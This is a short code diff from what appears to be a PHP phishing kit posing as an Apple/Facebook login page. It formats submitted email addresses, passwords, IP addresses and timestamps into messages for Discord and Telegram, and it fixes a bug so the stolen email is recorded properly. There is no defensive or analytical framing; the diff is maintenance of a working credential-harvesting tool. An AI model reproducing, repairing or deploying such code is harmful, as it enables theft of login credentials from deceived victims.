@@ -29,7 +29,7 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
                          . "<b>𝑷𝑨𝑺𝑺𝑾𝑶𝑹𝑫 #{$attempt}:</b> <code>{$password}</code>";
 
         $discordMessage = "**[{$ip}] - 𝑨𝑷𝑷𝑳𝑬 𝑭𝑨𝑪𝑬𝑩𝑶𝑶𝑲 𝑳𝑶𝑮𝑰𝑵  - [{$time}]**\n"
-                        . "**𝑬𝑴𝑨𝑰𝑳 𝑨𝑫𝑫𝑹𝑬𝑺𝑺 #${$attempt}:** `{$email}`\n"
+                        . "**𝑬𝑴𝑨𝑰𝑳 𝑨𝑫𝑫𝑹𝑬𝑺𝑺 #{$attempt}:** `{$email}`\n"
                         . "**𝑷𝑨𝑺𝑺𝑾𝑶𝑹𝑫 #{$attempt}:** `{$password}`";
 
         // ---------- TELEGRAM ----------
